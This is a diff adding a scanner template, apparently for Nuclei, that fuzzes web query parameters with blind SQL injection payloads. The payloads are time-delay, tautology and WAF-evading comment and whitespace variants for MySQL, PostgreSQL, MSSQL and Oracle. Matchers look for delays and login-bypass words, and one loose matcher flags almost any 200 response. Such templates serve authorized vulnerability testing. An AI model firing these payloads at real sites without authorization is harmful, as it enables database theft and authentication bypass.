@@ -1,0 +1,120 @@
+id: boolean-based-sqli-stealth
+
+info:
+  name: Boolean-Based Blind SQL Injection (Stealthy)
+  author: m0erbye
+  severity: high
+  description: |
+    Detects boolean-based blind SQL injection using stealthy, WAF-evading payloads.
+    Uses time delays and response analysis instead of obvious SQL syntax.
+  reference:
+    - https://owasp.org/www-community/attacks/Blind_SQL_Injection
+    - https://portswigger.net/web-security/sql-injection/blind
+  tags: sqli,blind,boolean,injection,stealth
+  metadata:
+    max-request: 25
+
+http:
+  - pre-condition:
+      - type: dsl
+        dsl:
+          - 'method == "GET"'
+
+    payloads:
+      # Stealthy time-based payloads (harder to detect)
+      sqli_payloads:
+        # MySQL time-based (legitimate looking)
+        - "1' AND SLEEP(5)-- "
+        - "1' AND BENCHMARK(5000000,MD5(1))-- "
+        - "1' AND (SELECT 1 FROM (SELECT(SLEEP(5)))A)-- "
+        # PostgreSQL time-based
+        - "1' AND pg_sleep(5)-- "
+        - "1' AND (SELECT CASE WHEN (1=1) THEN pg_sleep(5) END)-- "
+        # MSSQL time-based
+        - "1' WAITFOR DELAY '0:0:5'-- "
+        - "1' AND (SELECT COUNT(*) FROM sysusers AS sys1,sysusers AS sys2,sysusers AS sys3,sysusers AS sys4,sysusers AS sys5)-- "
+        # Oracle time-based
+        - "1' AND DBMS_LOCK.SLEEP(5)-- "
+        - "1' AND (SELECT COUNT(*) FROM all_users t1,all_users t2,all_users t3)-- "
+        # Boolean-based without obvious syntax
+        - "1' OR '1'='1"
+        - "1' OR 1-- "
+        - "1') OR ('1'='1"
+        - "1)) OR ((1=1"
+        # Obfuscated boolean
+        - "1' OR SLEEP(0)=0-- "
+        - "1' OR LENGTH(DATABASE())>0-- "
+        - "1' OR ASCII(SUBSTRING((SELECT user),1,1))>0-- "
+        # Space bypass techniques
+        - "1'/**/OR/**/1-- "
+        - "1'%0aOR%0a1-- "
+        - "1'%09OR%091-- "
+
+    fuzzing:
+      - part: query
+        type: postfix
+        mode: single
+        fuzz:
+          - "{{sqli_payloads}}"
+
+      - part: query
+        mode: single
+        keys:
+          - id
+          - search
+          - q
+          - query
+          - page
+          - name
+          - user
+          - email
+        fuzz:
+          - "{{sqli_payloads}}"
+
+    stop-at-first-match: true
+    
+    matchers-condition: or
+    matchers:
+      # Time-based detection (most reliable)
+      - type: dsl
+        name: time_based_detection
+        dsl:
+          - 'duration>=5'
+          - 'status_code == 200 || status_code == 302'
+        condition: and
+
+      # Response length variation detection
+      - type: dsl
+        name: response_variation
+        dsl:
+          - 'len(body) > 0'
+          - 'status_code == 200'
+        condition: and
+
+      # Successful authentication/bypass indicators
+      - type: word
+        name: successful_bypass
+        part: body
+        words:
+          - 'Welcome'
+          - 'Dashboard'
+          - 'Profile'
+          - 'Logged in'
+          - '"success":true'
+          - '"authenticated":true'
+        condition: or
+
+      # Exclude common false positives
+      - type: word
+        part: body
+        words:
+          - "Adminer"
+          - "phpMyAdmin"
+        negative: true
+
+    extractors:
+      - type: dsl
+        dsl:
+          - '"Response Time: " + string(duration)'
+          - '"Status Code: " + string(status_code)'
+          - '"Content Length: " + string(len(body))'
